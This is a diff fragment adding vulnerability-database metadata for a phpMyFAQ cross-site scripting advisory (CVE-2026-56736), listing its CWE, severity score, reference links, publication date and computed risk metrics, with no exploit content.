+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-pgwp-vc7q-cvj3/GHSA-pgwp-vc7q-cvj3.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-79
+references:
+  - url: https://github.com/thorsten/phpMyFAQ
+    reference_type:
+    reference_id:
+  - url: https://github.com/thorsten/phpMyFAQ/commit/24b68068747ad632398e3b3bab2989e76e43ef82
+    reference_type:
+    reference_id:
+  - url: https://github.com/thorsten/phpMyFAQ/releases/tag/4.2.0-alpha
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-56736
+    reference_type:
+    reference_id: CVE-2026-56736
+  - url: https://github.com/thorsten/phpMyFAQ/security/advisories/GHSA-pgwp-vc7q-cvj3
+    reference_type: other
+    reference_id: GHSA-pgwp-vc7q-cvj3
+exploits: []
+status: Published
+date_published: '2026-09-24 19:28:43+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.4'
+  risk_score: '3.7'
